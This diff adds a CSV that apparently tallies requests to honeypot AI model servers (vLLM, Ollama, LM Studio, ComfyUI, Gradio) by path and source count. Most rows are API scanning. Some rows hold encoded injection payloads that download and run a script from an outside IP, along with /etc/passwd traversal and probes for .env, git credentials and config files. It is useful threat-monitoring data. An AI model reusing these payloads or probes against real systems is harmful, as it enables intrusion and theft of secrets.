@@ -1,0 +1,463 @@
+count,service,method,path,unique_ips
+231,vLLM,POST,/v1/chat/completions,9
+216,vLLM,GET,/,153
+210,LM Studio,POST,/v1/chat/completions,12
+205,Ollama,POST,/v1/chat/completions,5
+161,ComfyUI,GET,/system_stats,42
+98,LM Studio,GET,/v1/models,29
+80,LM Studio,GET,/,65
+77,vLLM,GET,/v1/models,21
+69,ComfyUI,GET,/object_info,17
+63,LM Studio,GET,/props,3
+51,Ollama,GET,/api/tags,19
+49,vLLM,GET,/favicon.ico,49
+41,Ollama,GET,/api/ps,2
+40,Ollama,GET,/v1/models,5
+39,LM Studio,GET,/api/tags,7
+37,Ollama,GET,/api/version,10
+34,vLLM,GET,/props,4
+32,Ollama,GET,/props,2
+31,LM Studio,GET,/favicon.ico,30
+30,ComfyUI,GET,/,23
+30,ComfyUI,GET,/view,4
+29,Ollama,GET,/,22
+25,Ollama,POST,/api/chat,3
+23,ComfyUI,GET,/api/view,2
+22,Gradio,GET,/,17
+19,vLLM,GET,/health,12
+17,vLLM,POST,/,13
+16,ComfyUI,GET,/api/manager/version,7
+15,ComfyUI,GET,/queue,8
+14,vLLM,GET,/metrics,13
+12,vLLM,GET,/api/tags,6
+11,LM Studio,GET,/api/v0/models,11
+10,ComfyUI,GET,/history/197c6640-7de3-4e05-8018-f4998df5377b,1
+10,ComfyUI,GET,/history/48f0a632-e488-4297-9d67-b1cbc3cace14,1
+9,ComfyUI,POST,/prompt,6
+9,Ollama,GET,/favicon.ico,9
+8,ComfyUI,POST,/v1/chat/completions,2
+8,Ollama,POST,/api/show,2
+8,vLLM,GET,/sse,8
+7,ComfyUI,GET,/favicon.ico,7
+7,vLLM,GET,/files/,7
+7,vLLM,GET,/get_model_info,3
+7,vLLM,GET,/mcp,7
+7,vLLM,GET,/version,5
+6,ComfyUI,GET,/history/58cfce59-6b97-45d2-bc86-c41c648a1a6c,1
+6,Gradio,POST,/,2
+6,LM Studio,GET,/sse,6
+6,vLLM,GET,/api/mcp,6
+6,vLLM,GET,/downloads/,6
+6,vLLM,GET,/mcp/,6
+6,vLLM,GET,/openapi.json,6
+6,vLLM,GET,/pub/,6
+6,vLLM,HEAD,/,6
+6,vLLM,POST,/mcp,6
+5,ComfyUI,GET,/api/system_stats,5
+5,ComfyUI,GET,/manager/version,4
+5,Gradio,GET,/admin/v2/clusters,5
+5,Gradio,GET,/console/login/LoginForm.jsp,5
+5,Gradio,GET,/v1/models,3
+5,LM Studio,GET,/api/mcp,5
+5,LM Studio,GET,/mcp,5
+5,LM Studio,GET,/mcp/,5
+5,vLLM,POST,/jsonrpc,5
+4,ComfyUI,GET,/autodiscover/autodiscover.xml,1
+4,ComfyUI,GET,/ews/exchange.asmx,1
+4,ComfyUI,GET,/history,4
+4,ComfyUI,GET,/object_info/easy%20simpleMath,1
+4,Gradio,GET,/api/v1/version,3
+4,vLLM,GET,/api/version,4
+3,ComfyUI,GET,/api/manager/queue/status,2
+3,ComfyUI,GET,/api/object_info,2
+3,ComfyUI,GET,/api/userdata,3
+3,ComfyUI,GET,/prompt,3
+3,ComfyUI,GET,/v1/models,2
+3,Gradio,GET,/api/tags,2
+3,Gradio,GET,/config,2
+3,Gradio,POST,/forum/,1
+3,Gradio,POST,/v1/chat/completions,2
+3,LM Studio,GET,/api/config,3
+3,LM Studio,GET,/solr/admin/cores,3
+3,vLLM,GET,/.env,2
+3,vLLM,GET,/ai/site-profile.json,3
+3,vLLM,GET,/config.json,3
+3,vLLM,GET,/get_server_info,3
+3,vLLM,GET,/sitemap.xml,3
+3,vLLM,POST,/api/v1/chat/completions,1
+3,vLLM,POST,/forum/,1
+2,ComfyUI,GET,/api/extensions,2
+2,ComfyUI,GET,/api/history,2
+2,ComfyUI,GET,/api/manager,1
+2,ComfyUI,GET,/api/userdata/comfy.settings.json,2
+2,ComfyUI,GET,/embeddings,2
+2,ComfyUI,GET,/object_info/LoadTrainingDataset,2
+2,ComfyUI,GET,/v2/manager/version,1
+2,Gradio,GET,/actuator/gateway/routes/pwn,1
+2,Gradio,GET,/cgi-bin/account_mgr.cgi,1
+2,Gradio,GET,/health,2
+2,Gradio,POST,/actuator/gateway/refresh,1
+2,Gradio,POST,/cgi-bin/luci/;stok=/local,1
+2,Gradio,POST,/cgi-bin/luci/;stok=/locale,1
+2,Gradio,POST,/cgi-bin/mainfunction.cgi/apmcfgupload,1
+2,Gradio,POST,/goform/set_prohibiting,1
+2,Gradio,POST,/goform/systemCommand,1
+2,LM Studio,GET,/api/models,1
+2,LM Studio,GET,/api/ps,2
+2,LM Studio,GET,/app-ads.txt,2
+2,LM Studio,GET,/config.json,2
+2,LM Studio,GET,/health,2
+2,LM Studio,GET,/sitemap.xml,2
+2,LM Studio,GET,/solr/admin/info/system,2
+2,LM Studio,GET,/system_stats,2
+2,Ollama,GET,/api/v1/model,2
+2,Ollama,GET,/cgi-bin/authLogin.cgi,2
+2,Ollama,GET,/health,1
+2,Ollama,GET,/robots.txt,2
+2,Ollama,GET,/sitemap.xml,2
+2,Ollama,GET,/solr/admin/cores,2
+2,Ollama,GET,/solr/admin/info/system,2
+2,Ollama,POST,/api/generate,2
+2,Ollama,POST,/v1/messages,1
+2,vLLM,GET,/actuator/gateway/routes/pwn,1
+2,vLLM,GET,/api/ps,2
+2,vLLM,GET,/api/v0/models,1
+2,vLLM,GET,/cgi-bin/account_mgr.cgi,1
+2,vLLM,GET,/robots.txt,2
+2,vLLM,POST,/actuator/gateway/refresh,1
+2,vLLM,POST,/cgi-bin/luci/;stok=/local,1
+2,vLLM,POST,/cgi-bin/luci/;stok=/locale,1
+2,vLLM,POST,/cgi-bin/mainfunction.cgi/apmcfgupload,1
+2,vLLM,POST,/goform/set_prohibiting,1
+2,vLLM,POST,/goform/systemCommand,1
+1,ComfyUI,GET,/.env,1
+1,ComfyUI,GET,/api/config,1
+1,ComfyUI,GET,/api/customnode/getlist,1
+1,ComfyUI,GET,/api/embeddings,1
+1,ComfyUI,GET,/api/jobs,1
+1,ComfyUI,GET,/api/manager/db_mode,1
+1,ComfyUI,GET,/api/manager/notice,1
+1,ComfyUI,GET,/api/manager/security_level,1
+1,ComfyUI,GET,/api/ps,1
+1,ComfyUI,GET,/api/queue,1
+1,ComfyUI,GET,/api/sessions,1
+1,ComfyUI,GET,/api/settings,1
+1,ComfyUI,GET,/api/status,1
+1,ComfyUI,GET,/api/tags,1
+1,ComfyUI,GET,/api/userdata/default/comfy.settings.json,1
+1,ComfyUI,GET,/api/userdata/user/default/comfy.settings.json,1
+1,ComfyUI,GET,/api/v1/model,1
+1,ComfyUI,GET,/config/.env,1
+1,ComfyUI,GET,/config/config.json,1
+1,ComfyUI,GET,/customnode/getlist,1
+1,ComfyUI,GET,/data/config.json,1
+1,ComfyUI,GET,/extensions,1
+1,ComfyUI,GET,/get_server_info,1
+1,ComfyUI,GET,/manager/get_comfyworkflows_auth,1
+1,ComfyUI,GET,/manager/get_matrix_auth,1
+1,ComfyUI,GET,/manager/get_openart_auth,1
+1,ComfyUI,GET,/manager/notice,1
+1,ComfyUI,GET,/manager/share_option,1
+1,ComfyUI,GET,/manager/youml/settings,1
+1,ComfyUI,GET,/model/info,1
+1,ComfyUI,GET,/models/checkpoints,1
+1,ComfyUI,GET,/object_info/CheckpointLoaderSimple,1
+1,ComfyUI,GET,/object_info/StringFormat,1
+1,ComfyUI,GET,/oc_info,1
+1,ComfyUI,GET,/server_info,1
+1,ComfyUI,GET,/upload/image,1
+1,ComfyUI,GET,/v2/manager/get_matrix_auth,1
+1,ComfyUI,GET,/v2/manager/youml/settings,1
+1,ComfyUI,GET,/v2/userdata,1
+1,ComfyUI,GET,/zz-nope,1
+1,ComfyUI,GET,/zz-nope-1683155,1
+1,ComfyUI,POST,/api/upload/image,1
+1,Gradio,GET,/%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.exec%28new%20java.lang.String%5B%5D%7B%22%2Fbin%2Fsh%22%2C%22-c%22%2C%22wget%20-qO%20%2Ftmp%2Fl%20http%3A%2F%2F185.242.3.103%2F%3Bsh%20%2Ftmp%2Fl%22%7D%29.getInputStream%28%29%2C%22utf-8%22%29%29.%28%40com.opensymphony.webwork.ServletActionContext%40getResponse%28%29.setHeader%28%22X-Cmd-Response%22%2C%23a%29%29%7D/,1
+1,Gradio,GET,/HNAP1/,1
+1,Gradio,GET,/api/mcp,1
+1,Gradio,GET,/api/ps,1
+1,Gradio,GET,/api/v1/model,1
+1,Gradio,GET,/api/v1/totp/user-backup-code/../../license/keys-status/%3b%77%67%65%74%20%2d%71%4f%20%2f%74%6d%70%2f%6c%20%68%74%74%70%3a%2f%2f%31%38%35%2e%32%34%32%2e%33%2e%31%30%33%2f%3b%73%68%20%2f%74%6d%70%2f%6c%3b,1
+1,Gradio,GET,/api/version,1
+1,Gradio,GET,/boafrm/formSysCmd,1
+1,Gradio,GET,/cgi-bin/admin.cgi,1
+1,Gradio,GET,/cgi-bin/luci/;stok=/expert/maintenance/diagnostic/nslookup,1
+1,Gradio,GET,/cgi-bin/nas_sharing.cgi,1
+1,Gradio,GET,/device.rsp,1
+1,Gradio,GET,/favicon.ico,1
+1,Gradio,GET,/mcp,1
+1,Gradio,GET,/mcp/,1
+1,Gradio,GET,/sdapi/v1/options,1
+1,Gradio,GET,/sdapi/v1/sd-models,1
+1,Gradio,GET,/sse,1
+1,Gradio,GET,/system_stats,1
+1,Gradio,GET,/userRpm/WlanNetworkRpm.htm,1
+1,Gradio,GET,/xwiki/bin/get/Main/SolrSearch,1
+1,Gradio,HEAD,/,1
+1,Gradio,POST,/GponForm/diag_Form,1
+1,Gradio,POST,/actuator/gateway/routes/pwn,1
+1,Gradio,POST,/api/jobs/,1
+1,Gradio,POST,/api/v1/validate/code,1
+1,Gradio,POST,/apply.cgi,1
+1,Gradio,POST,/cgi-bin/mainfunction.cgi,1
+1,Gradio,POST,/cgi-bin/supervisor/Factory.cgi,1
+1,Gradio,POST,/conf_mail.php,1
+1,Gradio,POST,/dir.html,1
+1,Gradio,POST,/goform/SetIPTVCfg,1
+1,Gradio,POST,/goform/mp,1
+1,Gradio,POST,/hax,1
+1,Gradio,POST,/hndUnblock.cgi,1
+1,Gradio,POST,/lib/phpunit/phpunit/src/Util/PHP/eval-stdin.php,1
+1,Gradio,POST,/loginok.html,1
+1,Gradio,POST,/manager_dev_ping_t,1
+1,Gradio,POST,/protocol.csp,1
+1,Gradio,POST,/template/aui/text-inline.vm,1
+1,Gradio,POST,/tmUnblock.cgi,1
+1,Gradio,POST,/ubus/,1
+1,Gradio,POST,/upnp/control/WANIPConnection1,1
+1,Gradio,POST,/user/register,1
+1,Gradio,POST,/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php,1
+1,Gradio,PUT,/SDK/webLanguage,1
+1,LM Studio,GET,/%24%7B%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.exec%28%22echo%20SMSTART%3B%20id%3B%20echo%20SMEND%22%29.getInputStream%28%29%29%7D/,1
+1,LM Studio,GET,/.env,1
+1,LM Studio,GET,/.env.backup,1
+1,LM Studio,GET,/.env.bak,1
+1,LM Studio,GET,/.env.dev,1
+1,LM Studio,GET,/.env.development,1
+1,LM Studio,GET,/.env.local,1
+1,LM Studio,GET,/.env.old,1
+1,LM Studio,GET,/.env.production,1
+1,LM Studio,GET,/.env.staging,1
+1,LM Studio,GET,/.env.test,1
+1,LM Studio,GET,/.git/,1
+1,LM Studio,GET,/ai/site-profile.json,1
+1,LM Studio,GET,/api/.env,1
+1,LM Studio,GET,/api/env,1
+1,LM Studio,GET,/api/sessions,1
+1,LM Studio,GET,/api/status,1
+1,LM Studio,GET,/api/v0/models/status,1
+1,LM Studio,GET,/api/v1/model,1
+1,LM Studio,GET,/api/version,1
+1,LM Studio,GET,/app/.env,1
+1,LM Studio,GET,/assets/config.json,1
+1,LM Studio,GET,/backend/.env,1
+1,LM Studio,GET,/backup/,1
+1,LM Studio,GET,/backup/.env,1
+1,LM Studio,GET,/backups/,1
+1,LM Studio,GET,/build/,1
+1,LM Studio,GET,/cgi-bin/authLogin.cgi,1
+1,LM Studio,GET,/conf/,1
+1,LM Studio,GET,/config.js,1
+1,LM Studio,GET,/config/,1
+1,LM Studio,GET,/config/env,1
+1,LM Studio,GET,/csrf-token,1
+1,LM Studio,GET,/data/,1
+1,LM Studio,GET,/db/,1
+1,LM Studio,GET,/deploy/,1
+1,LM Studio,GET,/dist/,1
+1,LM Studio,GET,/dump/,1
+1,LM Studio,GET,/env.js,1
+1,LM Studio,GET,/env/,1
+1,LM Studio,GET,/files/,1
+1,LM Studio,GET,/get_server_info,1
+1,LM Studio,GET,/html/,1
+1,LM Studio,GET,/index.php/,1
+1,LM Studio,GET,/info.php,1
+1,LM Studio,GET,/model/info,1
+1,LM Studio,GET,/models,1
+1,LM Studio,GET,/old/,1
+1,LM Studio,GET,/openapi.json,1
+1,LM Studio,GET,/phpinfo,1
+1,LM Studio,GET,/pods,1
+1,LM Studio,GET,/public/,1
+1,LM Studio,GET,/public/plugins/alertlist/..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd,1
+1,LM Studio,GET,/public/plugins/alertlist/..%2F..%2F..%2F..%2Fetc%2Fpasswd,1
+1,LM Studio,GET,/public/plugins/alertlist/..%2F..%2F..%2Fetc%2Fpasswd,1
+1,LM Studio,GET,/release/,1
+1,LM Studio,GET,/robots.txt,1
+1,LM Studio,GET,/runtime-config.js,1
+1,LM Studio,GET,/server/.env,1
+1,LM Studio,GET,/server_info,1
+1,LM Studio,GET,/settings.json,1
+1,LM Studio,GET,/site/,1
+1,LM Studio,GET,/sql/,1
+1,LM Studio,GET,/static/,1
+1,LM Studio,GET,/status,1
+1,LM Studio,GET,/uploads/,1
+1,LM Studio,GET,/v1/completions,1
+1,LM Studio,GET,/v1/internal/model/info,1
+1,LM Studio,GET,/v2/_catalog,1
+1,LM Studio,GET,/www/,1
+1,LM Studio,GET,/wwwroot/,1
+1,LM Studio,POST,/api/chat,1
+1,LM Studio,POST,/mcp,1
+1,Ollama,GET,/.well-known/security.txt,1
+1,Ollama,GET,/api/v1/info,1
+1,Ollama,GET,/config.json,1
+1,Ollama,GET,/info,1
+1,Ollama,GET,/llms.txt,1
+1,Ollama,GET,/system_stats,1
+1,Ollama,GET,/v2/_catalog,1
+1,Ollama,GET,/version,1
+1,vLLM,GET,/%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.exec%28new%20java.lang.String%5B%5D%7B%22%2Fbin%2Fsh%22%2C%22-c%22%2C%22wget%20-qO%20%2Ftmp%2Fl%20http%3A%2F%2F185.242.3.103%2F%3Bsh%20%2Ftmp%2Fl%22%7D%29.getInputStream%28%29%2C%22utf-8%22%29%29.%28%40com.opensymphony.webwork.ServletActionContext%40getResponse%28%29.setHeader%28%22X-Cmd-Response%22%2C%23a%29%29%7D/,1
+1,vLLM,GET,/.composer/auth.json,1
+1,vLLM,GET,/.env.backup,1
+1,vLLM,GET,/.env.local,1
+1,vLLM,GET,/.env.production,1
+1,vLLM,GET,/.env.vault,1
+1,vLLM,GET,/.git-credentials,1
+1,vLLM,GET,/.git.bak/,1
+1,vLLM,GET,/.git.bak/HEAD,1
+1,vLLM,GET,/.git.bak/config,1
+1,vLLM,GET,/.git.bak/reconx-7a2692a53734,1
+1,vLLM,GET,/.git/,1
+1,vLLM,GET,/.git/HEAD,1
+1,vLLM,GET,/.git/config,1
+1,vLLM,GET,/.git/reconx-7fab451d25dc,1
+1,vLLM,GET,/.hg/hgrc,1
+1,vLLM,GET,/.hg/reconx-9fbdc8efd039,1
+1,vLLM,GET,/.hg/requires,1
+1,vLLM,GET,/.npmrc,1
+1,vLLM,GET,/.svn/entries,1
+1,vLLM,GET,/.svn/format,1
+1,vLLM,GET,/.svn/reconx-6e81cff249c2,1
+1,vLLM,GET,/.svn/wc.db,1
+1,vLLM,GET,/@id/__vite-browser-external:NxTest,1
+1,vLLM,GET,/@vite/client,1
+1,vLLM,GET,/Gemfile.lock,1
+1,vLLM,GET,/HNAP1/,1
+1,vLLM,GET,/Pipfile.lock,1
+1,vLLM,GET,/Web/Auth,1
+1,vLLM,GET,/__l2s_debug_probe__,1
+1,vLLM,GET,/_ignition/health-check,1
+1,vLLM,GET,/_next/static/chunks/main.js.map,1
+1,vLLM,GET,/admin/,1
+1,vLLM,GET,/admin/@id/__vite-browser-external:NxTest,1
+1,vLLM,GET,/admin/@vite/client,1
+1,vLLM,GET,/api/v1/model,1
+1,vLLM,GET,/api/v1/models,1
+1,vLLM,GET,/api/v1/totp/user-backup-code/../../license/keys-status/%3b%77%67%65%74%20%2d%71%4f%20%2f%74%6d%70%2f%6c%20%68%74%74%70%3a%2f%2f%31%38%35%2e%32%34%32%2e%33%2e%31%30%33%2f%3b%73%68%20%2f%74%6d%70%2f%6c%3b,1
+1,vLLM,GET,/api/v1/version,1
+1,vLLM,GET,/api/v2/heartbeat,1
+1,vLLM,GET,/app/,1
+1,vLLM,GET,/app/@id/__vite-browser-external:NxTest,1
+1,vLLM,GET,/app/@vite/client,1
+1,vLLM,GET,/appsettings.json,1
+1,vLLM,GET,/assets/index.js.map,1
+1,vLLM,GET,/autodiscover/autodiscover.xml,1
+1,vLLM,GET,/backup/.git/,1
+1,vLLM,GET,/backup/.git/HEAD,1
+1,vLLM,GET,/backup/.git/config,1
+1,vLLM,GET,/backup/.git/reconx-1b97fffcf1b4,1
+1,vLLM,GET,/boafrm/formSysCmd,1
+1,vLLM,GET,/build/static/js/main.js.map,1
+1,vLLM,GET,/bun.lock,1
+1,vLLM,GET,/cgi-bin/admin.cgi,1
+1,vLLM,GET,/cgi-bin/authLogin.cgi,1
+1,vLLM,GET,/cgi-bin/luci/;stok=/expert/maintenance/diagnostic/nslookup,1
+1,vLLM,GET,/cgi-bin/nas_sharing.cgi,1
+1,vLLM,GET,/client/,1
+1,vLLM,GET,/client/@id/__vite-browser-external:NxTest,1
+1,vLLM,GET,/client/@vite/client,1
+1,vLLM,GET,/composer.lock,1
+1,vLLM,GET,/console/,1
+1,vLLM,GET,/console/@id/__vite-browser-external:NxTest,1
+1,vLLM,GET,/console/@vite/client,1
+1,vLLM,GET,/dashboard/,1
+1,vLLM,GET,/dashboard/@id/__vite-browser-external:NxTest,1
+1,vLLM,GET,/dashboard/@vite/client,1
+1,vLLM,GET,/dev/,1
+1,vLLM,GET,/dev/@id/__vite-browser-external:NxTest,1
+1,vLLM,GET,/dev/@vite/client,1
+1,vLLM,GET,/device.rsp,1
+1,vLLM,GET,/dist/assets/index.js.map,1
+1,vLLM,GET,/ews/exchange.asmx,1
+1,vLLM,GET,/fp|ipe,1
+1,vLLM,GET,/go.sum,1
+1,vLLM,GET,/html/.git/,1
+1,vLLM,GET,/html/.git/HEAD,1
+1,vLLM,GET,/html/.git/config,1
+1,vLLM,GET,/html/.git/reconx-78cfb1421087,1
+1,vLLM,GET,/ip,1
+1,vLLM,GET,/lib/,1
+1,vLLM,GET,/mcp-sse,1
+1,vLLM,GET,/models,1
+1,vLLM,GET,/nice%20ports%2C/Tri%6Eity.txt%2ebak,1
+1,vLLM,GET,/node_modules/,1
+1,vLLM,GET,/node_modules/.package-lock.json,1
+1,vLLM,GET,/old/.git/,1
+1,vLLM,GET,/old/.git/HEAD,1
+1,vLLM,GET,/old/.git/config,1
+1,vLLM,GET,/old/.git/reconx-26627c56a90b,1
+1,vLLM,GET,/package-lock.json,1
+1,vLLM,GET,/pnpm-lock.yaml,1
+1,vLLM,GET,/portal/,1
+1,vLLM,GET,/portal/@id/__vite-browser-external:NxTest,1
+1,vLLM,GET,/portal/@vite/client,1
+1,vLLM,GET,/public/.git/,1
+1,vLLM,GET,/public/.git/HEAD,1
+1,vLLM,GET,/public/.git/config,1
+1,vLLM,GET,/public/.git/reconx-c94fb33df96e,1
+1,vLLM,GET,/reconx-2dc774cf0faf,1
+1,vLLM,GET,/requirements.txt,1
+1,vLLM,GET,/sellers.json,1
+1,vLLM,GET,/solr/admin/cores,1
+1,vLLM,GET,/solr/admin/info/system,1
+1,vLLM,GET,/static/favicon.svg,1
+1,vLLM,GET,/static/js/main.js.map,1
+1,vLLM,GET,/storage/logs/laravel.log,1
+1,vLLM,GET,/system_stats,1
+1,vLLM,GET,/telescope/requests,1
+1,vLLM,GET,/ui/,1
+1,vLLM,GET,/ui/@id/__vite-browser-external:NxTest,1
+1,vLLM,GET,/ui/@vite/client,1
+1,vLLM,GET,/uploads/,1
+1,vLLM,GET,/userRpm/WlanNetworkRpm.htm,1
+1,vLLM,GET,/v1-openai/models,1
+1,vLLM,GET,/v1/completions,1
+1,vLLM,GET,/v1/model,1
+1,vLLM,GET,/v2/_catalog,1
+1,vLLM,GET,/vendor/,1
+1,vLLM,GET,/vendor/autoload.php,1
+1,vLLM,GET,/vendor/composer/installed.json,1
+1,vLLM,GET,/vite/,1
+1,vLLM,GET,/vite/@id/__vite-browser-external:NxTest,1
+1,vLLM,GET,/vite/@vite/client,1
+1,vLLM,GET,/web/,1
+1,vLLM,GET,/web/@id/__vite-browser-external:NxTest,1
+1,vLLM,GET,/web/@vite/client,1
+1,vLLM,GET,/wp-config.php,1
+1,vLLM,GET,/www.git/,1
+1,vLLM,GET,/www.git/HEAD,1
+1,vLLM,GET,/www.git/config,1
+1,vLLM,GET,/www.git/reconx-559a3186d9eb,1
+1,vLLM,GET,/xwiki/bin/get/Main/SolrSearch,1
+1,vLLM,GET,/yarn.lock,1
+1,vLLM,POST,/GponForm/diag_Form,1
+1,vLLM,POST,/actuator/gateway/routes/pwn,1
+1,vLLM,POST,/api,1
+1,vLLM,POST,/api/jobs/,1
+1,vLLM,POST,/api/v1/validate/code,1
+1,vLLM,POST,/apply.cgi,1
+1,vLLM,POST,/cgi-bin/mainfunction.cgi,1
+1,vLLM,POST,/cgi-bin/supervisor/Factory.cgi,1
+1,vLLM,POST,/conf_mail.php,1
+1,vLLM,POST,/dir.html,1
+1,vLLM,POST,/goform/SetIPTVCfg,1
+1,vLLM,POST,/goform/mp,1
+1,vLLM,POST,/hax,1
+1,vLLM,POST,/hndUnblock.cgi,1
+1,vLLM,POST,/lib/phpunit/phpunit/src/Util/PHP/eval-stdin.php,1
+1,vLLM,POST,/login,1
+1,vLLM,POST,/loginok.html,1
+1,vLLM,POST,/manager_dev_ping_t,1
+1,vLLM,POST,/protocol.csp,1
+1,vLLM,POST,/template/aui/text-inline.vm,1
+1,vLLM,POST,/tmUnblock.cgi,1
+1,vLLM,POST,/ubus/,1
+1,vLLM,POST,/upnp/control/WANIPConnection1,1
+1,vLLM,POST,/user/register,1
+1,vLLM,POST,/v1/completions,1
+1,vLLM,POST,/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php,1
+1,vLLM,POST,/vpnupload.cgi,1
+1,vLLM,PUT,/SDK/webLanguage,1
